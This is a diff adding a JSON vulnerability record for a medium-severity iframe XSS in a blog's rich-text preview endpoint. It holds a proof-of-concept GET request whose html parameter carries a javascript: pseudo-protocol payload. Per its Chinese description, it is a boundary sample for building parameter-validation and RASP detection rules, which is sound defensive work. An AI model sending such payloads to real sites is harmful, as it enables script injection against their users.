@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0048",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "富文本预览接口 iframe XSS",
+  "severity": "medium",
+  "target": {"scheme": "https", "host": "blog.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://blog.example.com/rich/preview?html=%3Ciframe%20src%3D%22javascript%3Aalert%281%29%22%3E",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://blog.example.com/"
+    },
+    "query": {"html": "<iframe src=\"javascript:alert(1)\">"},
+    "client_ip": "203.0.113.112"
+  },
+  "description": "边界样本：javascript 伪协议载荷，生成参数校验与 RASP 检测规则"
+}
